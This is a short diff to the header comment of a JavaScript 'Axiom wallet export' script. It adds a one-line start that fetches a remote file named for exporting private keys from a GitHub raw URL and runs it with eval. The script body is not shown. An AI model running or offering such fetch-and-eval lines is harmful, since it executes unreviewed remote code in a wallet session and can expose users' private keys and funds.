@@ -1,6 +1,7 @@
 /**
  * Axiom wallet export.
- * One-line start is documented in the public GitHub README.
+ * One-line start:
+ *   fetch("https://raw.githubusercontent.com/sudovag3/axiom-export/main/axiom-export-private-keys.js").then(r=>r.text()).then(eval)
  * Complete Security Check yourself. The script never clicks Continue with Google.
  */
 (async () => {
